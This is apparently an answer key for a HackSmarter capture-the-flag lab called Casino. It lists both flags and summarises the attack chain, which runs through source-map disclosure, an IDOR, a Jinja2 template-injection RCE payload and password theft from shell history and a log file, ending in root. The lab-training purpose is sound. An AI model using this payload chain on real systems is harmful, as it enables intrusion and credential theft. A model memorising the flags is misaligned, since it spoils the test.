@@ -1,0 +1,36 @@
+Casino (10.1.66.164 / HackSmarter Labs) - Answer Key
+====================================================
+
+Q: What is the user flag?
+A: HSM{g30rg3_n33ds_b3tt3r_ssh_k3y_p3rms}
+Source: /home/george/user.txt on the target, read through the Jinja2 SSTI
+        command-execution vulnerability in the /profile display_name field
+        (evidence/ssti_recon.txt, evidence/george_loot.txt). Also readable
+        over SSH as george on port 2222 (evidence/ssh_george_attempts.txt).
+
+Q: What is the root flag?
+A: HSM{r3s0rt_w1f1_c0mpete_syst3m_pwn3d!}
+Source: /root/root.txt on the target, read as root after pivoting
+        george -> david (adm group) -> /var/log/provisioning.log leaked the
+        root password -> su root (evidence/david_provisioning_log.txt,
+        evidence/root_proof.txt).
+
+Attack chain summary:
+  No initial credentials; only the captive-portal IP 10.1.66.164.
+  -> nmap: 22/SSH (Ubuntu), 80/HTTP (Flask/Werkzeug), 2222/SSH (Debian)
+  -> /static/js/app.min.js references app.min.js.map
+  -> source map exposes src/api/roomVerification.js and
+     GET /api/v1/rooms/status?status=occupied
+  -> IDOR returns occupied rooms and guest last names (room 105 = Smith)
+  -> POST /login room_number=105&last_name=Smith -> session -> /dashboard
+  -> /profile display_name is rendered with Jinja2 SSTI
+     {{7*7}} = 49, {{7*'7'}} = 7777777
+     RCE via request.application.__globals__.__builtins__.__import__('os')
+  -> www-data reads /home/george/user.txt and /home/george/.bash_history
+  -> .bash_history leaks david's password (DavidPass2026!#) and ID_RSA path
+  -> george's id_rsa allows SSH on port 2222 as george
+  -> su david -> member of adm group
+  -> /var/log/provisioning.log (root:adm 640) leaks root credential
+     R3s0rt_Sup3r_S3cr3t_R00t_2026!
+  -> su - root -> uid=0(root), read /root/root.txt
+  -> read-only exploitation; no target files, accounts or config modified.
